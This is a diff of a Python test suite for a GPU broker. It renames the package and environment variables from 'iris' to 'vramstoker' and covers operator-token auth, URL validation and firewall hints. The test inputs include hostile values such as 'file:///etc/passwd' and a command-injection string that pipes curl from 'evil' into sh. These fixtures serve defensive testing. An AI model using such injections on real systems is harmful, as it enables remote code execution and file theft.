@@ -14,14 +14,14 @@ from argus_cortex.gpu_wire import TenantManifest
 from fastapi.testclient import TestClient
 from typer.testing import CliRunner
 
-from argus_iris.broker import probe as probe_mod
-from argus_iris.broker.caller_token import GENERATE_ENV, OPERATOR_TOKEN_FILE, ensure_caller_token
-from argus_iris.broker.config import BrokerConfig
-from argus_iris.broker.probe import probe
-from argus_iris.broker.state import Broker
-from argus_iris.cli import app as cli
-from argus_iris.models import ContainerEntry, NodeSnapshot, PortMap
-from argus_iris.server.app import create_app
+from vramstoker.broker import probe as probe_mod
+from vramstoker.broker.caller_token import GENERATE_ENV, OPERATOR_TOKEN_FILE, ensure_caller_token
+from vramstoker.broker.config import BrokerConfig
+from vramstoker.broker.probe import probe
+from vramstoker.broker.state import Broker
+from vramstoker.cli import app as cli
+from vramstoker.models import ContainerEntry, NodeSnapshot, PortMap
+from vramstoker.server.app import create_app
 
 OP = {"Authorization": "Bearer op-tok"}
 CALLER = {"Authorization": "Bearer caller-tok"}
@@ -34,8 +34,8 @@ COMFY = {"node": "lab", "adapter": "comfyui", "base_url": "http://192.168.1.20:8
 
 @pytest.fixture
 def env(tmp_path, monkeypatch):
-    monkeypatch.setenv("IRIS_STATE_DIR", str(tmp_path))
-    monkeypatch.setenv("IRIS_OPERATOR_TOKEN", "op-tok")
+    monkeypatch.setenv("VRAMSTOKER_STATE_DIR", str(tmp_path))
+    monkeypatch.setenv("VRAMSTOKER_OPERATOR_TOKEN", "op-tok")
     monkeypatch.setenv("ARGUS_GPU_BROKER_TOKEN", "caller-tok")
     monkeypatch.delenv(GENERATE_ENV, raising=False)
     return tmp_path
@@ -52,13 +52,13 @@ def client_for(broker: Broker) -> TestClient:
 def test_operator_routes_need_the_operator_token_not_the_callers(env, monkeypatch):
     client = client_for(make_broker())
     assert client.get("/operator").status_code == 401
-    assert client.get("/operator", headers=CALLER).status_code == 401  # a service's token cannot edit iris
+    assert client.get("/operator", headers=CALLER).status_code == 401  # a service's token cannot edit vramstoker
     assert client.put("/operator/nodes/lab", json={"agent_url": "http://x:9110"}, headers=CALLER).status_code == 401
     assert client.post("/operator/probe", json={"url": "http://x"}, headers=CALLER).status_code == 401
     assert client.get("/health").json()["operator_token"] is True
-    monkeypatch.delenv("IRIS_OPERATOR_TOKEN")
+    monkeypatch.delenv("VRAMSTOKER_OPERATOR_TOKEN")
     closed = client.get("/operator", headers=OP)
-    assert closed.status_code == 403 and "IRIS_OPERATOR_TOKEN" in closed.json()["detail"]
+    assert closed.status_code == 403 and "VRAMSTOKER_OPERATOR_TOKEN" in closed.json()["detail"]
     assert client.get("/health").json()["operator_token"] is False
 
 
@@ -124,7 +124,7 @@ def test_the_config_file_wins_and_bad_entries_are_refused(env):
     assert client.put("/operator/services/c", json=COMFY, headers=OP).status_code == 409  # no node "lab" yet
     client.put("/operator/nodes/lab", json={"agent_url": "http://192.168.1.20:9110"}, headers=OP)
     for bad in (
-        {**COMFY, "token_env": "IRIS_AGENT_TOKEN"},  # no pointing an existing secret at a new host
+        {**COMFY, "token_env": "VRAMSTOKER_AGENT_TOKEN"},  # no pointing an existing secret at a new host
         {**COMFY, "base_url": "file:///etc/passwd"},
         {**COMFY, "base_url": "http://user:pw@host:1"},
         {**COMFY, "adapter": "nope"},
@@ -158,15 +158,15 @@ def test_an_agent_cannot_take_an_operator_nodes_name(env):
 
 def test_a_standalone_broker_generates_the_operator_token_too(env, monkeypatch, tmp_path):
     monkeypatch.setenv(GENERATE_ENV, "1")
-    monkeypatch.setenv("IRIS_OPERATOR_TOKEN", "")
+    monkeypatch.setenv("VRAMSTOKER_OPERATOR_TOKEN", "")
     monkeypatch.setenv("ARGUS_GPU_BROKER_TOKEN", "")
     ensure_caller_token(BrokerConfig.model_validate(CONFIG))
     import os  # noqa: PLC0415
 
-    op, caller = os.environ["IRIS_OPERATOR_TOKEN"], os.environ["ARGUS_GPU_BROKER_TOKEN"]
+    op, caller = os.environ["VRAMSTOKER_OPERATOR_TOKEN"], os.environ["ARGUS_GPU_BROKER_TOKEN"]
     assert op and caller and op != caller
     assert (tmp_path / OPERATOR_TOKEN_FILE).read_text().strip() == op
-    cfg = tmp_path / "iris.yaml"
+    cfg = tmp_path / "vramstoker.yaml"
     cfg.write_text("nodes:\n  gpu0:\n    agent_url: http://127.0.0.1:9110\n")
     shown = CliRunner().invoke(cli, ["token", "--operator", "--config", str(cfg)])
     assert shown.exit_code == 0 and shown.stdout.strip() == op
@@ -248,7 +248,7 @@ async def test_a_timeout_gives_firewall_rules_for_each_system(monkeypatch):
 
 
 @pytest.mark.parametrize("url", ["ftp://x/", "http:///nohost", "http://u:p@h/", "http://h:99999/", "http://h:0/"])
-async def test_urls_iris_cannot_use_stop_at_parse(url):
+async def test_urls_vramstoker_cannot_use_stop_at_parse(url):
     async with httpx.AsyncClient() as client:
         out = await probe(url, client)
     assert not out.ok and out.steps[-1].step == "parse"
@@ -281,7 +281,7 @@ def test_an_operator_service_on_an_announced_node_survives_a_restart(env):
     client = client_for(broker)
     on_gpu1 = {**COMFY, "node": "gpu1", "base_url": "http://192.168.1.21:8188"}
     assert client.put("/operator/services/comfy1", json=on_gpu1, headers=OP).status_code == 200
-    again = make_broker()  # loads registrations.json from IRIS_STATE_DIR
+    again = make_broker()  # loads registrations.json from VRAMSTOKER_STATE_DIR
     assert any(s.id == "comfy1" and s.node == "gpu1" for s in again.config.services)
 
 
@@ -308,9 +308,9 @@ def test_an_announced_node_with_operator_services_is_not_forgotten(env):
 
 
 async def test_the_agent_token_goes_to_an_operator_node_only_after_its_agent_announced(env, monkeypatch):
-    from argus_iris.broker.actions import ActionError, container_action  # noqa: PLC0415
+    from vramstoker.broker.actions import ActionError, container_action  # noqa: PLC0415
 
-    monkeypatch.setenv("IRIS_AGENT_TOKEN", "agent-secret")
+    monkeypatch.setenv("VRAMSTOKER_AGENT_TOKEN", "agent-secret")
     sent: list[httpx.Request] = []
 
     def agent(request: httpx.Request) -> httpx.Response:
@@ -347,7 +347,7 @@ async def test_the_agent_token_goes_to_an_operator_node_only_after_its_agent_ann
 
 
 def operator_service(service_id: str):
-    from argus_iris.broker.registry import OperatorService  # noqa: PLC0415
+    from vramstoker.broker.registry import OperatorService  # noqa: PLC0415
 
     return OperatorService.model_validate({**COMFY, "id": service_id})
 
@@ -510,7 +510,7 @@ async def test_a_url_httpx_refuses_stops_at_parse(host):
 
 
 def test_a_firewall_hint_does_not_paste_an_untrusted_source():
-    from argus_iris.broker.probe import _firewall  # noqa: PLC0415
+    from vramstoker.broker.probe import _firewall  # noqa: PLC0415
 
     hostile = "1.2.3.4; curl evil|sh"
     text = " ".join(_firewall(11434, hostile).try_)
